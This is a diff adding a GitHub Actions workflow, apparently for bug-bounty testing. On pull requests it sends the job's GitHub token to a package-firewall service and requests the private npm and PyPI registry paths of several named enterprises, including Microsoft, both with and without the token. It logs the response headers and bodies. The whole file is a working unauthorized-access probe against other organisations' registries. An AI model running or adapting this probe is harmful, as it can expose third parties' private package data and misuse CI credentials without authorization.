@@ -1,0 +1,38 @@
+name: bbtest-7ef3ad
+
+on:
+  pull_request:
+
+permissions:
+  contents: read
+
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    steps:
+      - name: probe
+        env:
+          GH_TOKEN: ${{ github.token }}
+        run: |
+          set +e
+          HOST="https://package-firewall.githubapp.com"
+          B64=$(printf 'token:%s' "$GH_TOKEN" | base64 -w0)
+          echo "token length: ${#GH_TOKEN}"
+          probe() {
+            local label="$1"; shift
+            echo "===== $label ====="
+            curl --http1.1 -sS --max-time 40 -D - -o /tmp/body "$@" 2>&1
+            echo "---BODY-FIRST-400---"
+            head -c 400 /tmp/body
+            echo
+            echo "---END---"
+            sleep 1
+          }
+          for s in dsb-no asurion-emu gsoft microsoft; do
+            probe "anon-npm-$s" "$HOST/npm/enterprises/$s/lodash"
+            probe "bot-npm-$s" -H "Authorization: Bearer $GH_TOKEN" "$HOST/npm/enterprises/$s/lodash"
+            probe "anon-pypi-simple-$s" "$HOST/pypi/enterprises/$s/simple/"
+            probe "bot-pypi-simple-$s" -H "Authorization: Basic $B64" "$HOST/pypi/enterprises/$s/simple/"
+            probe "anon-pypi-lodash-$s" "$HOST/pypi/enterprises/$s/simple/lodash/"
+            probe "bot-pypi-lodash-$s" -H "Authorization: Basic $B64" "$HOST/pypi/enterprises/$s/simple/lodash/"
+          done
